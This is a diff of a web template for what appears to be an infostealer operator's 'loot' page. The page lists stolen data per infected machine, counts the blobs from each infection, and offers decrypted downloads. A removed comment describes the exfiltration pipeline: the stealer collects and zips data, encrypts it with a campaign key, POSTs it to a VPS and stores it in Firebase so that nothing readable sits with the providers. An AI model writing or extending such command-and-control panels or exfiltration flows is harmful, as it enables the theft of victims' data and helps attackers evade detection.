@@ -1,13 +1,31 @@
 {% extends "base.html" %}
-{% block title %}RBH — loot{% endblock %}
+{% block title %}RBH - loot{% endblock %}
 {% block main %}
+<h2>Loot</h2>
+<p class="muted">Collected per machine, one blob per infection. Ciphertext at
+rest — decrypted here only on download.</p>
+{% if not machines %}
+<p class="muted">Nothing collected yet. The pipe uploads after the first
+install on a machine.</p>
+{% endif %}
+{% for m in machines %}
 <div class="card">
-    <h2>Loot</h2>
-    <span class="muted">
-        phase B — the loot pipe lands with the stealer remake.
-        flow: stealer collects → zip → AES-256-GCM (campaign key) → POST /loot/&lt;campaign&gt;
-        → VPS streams ciphertext into Firebase → this page lists the bucket and
-        decrypts on download. nothing rests on the VPS, nothing readable on Google.
-    </span>
+    <h3>Machine {{ m.serial }} <span class="muted">— {{ m.count }} blob{{ 's' if m.count != 1 }}, {{ (m.total / 1024) | round(1) }} KB, last {{ m.when }}</span></h3>
+    {% for b in m.builds %}
+    <div class="lootbuild">
+        <strong>{{ b.build }}</strong> <span class="muted">— {{ (b.size / 1024) | round(1) }} KB</span>
+        <table>
+            <tr><th>stamp</th><th>size</th><th></th></tr>
+            {% for name, size, mtime in b.blobs %}
+            <tr>
+                <td>{{ name.replace('.loot','') }}</td>
+                <td>{{ (size / 1024) | round(1) }} KB</td>
+                <td><a href="{{ url_for('loot_download', build=b.build, serial=m.serial, stamp=name.replace('.loot','')) }}">download (decrypted)</a></td>
+            </tr>
+            {% endfor %}
+        </table>
+    </div>
+    {% endfor %}
 </div>
+{% endfor %}
 {% endblock %}
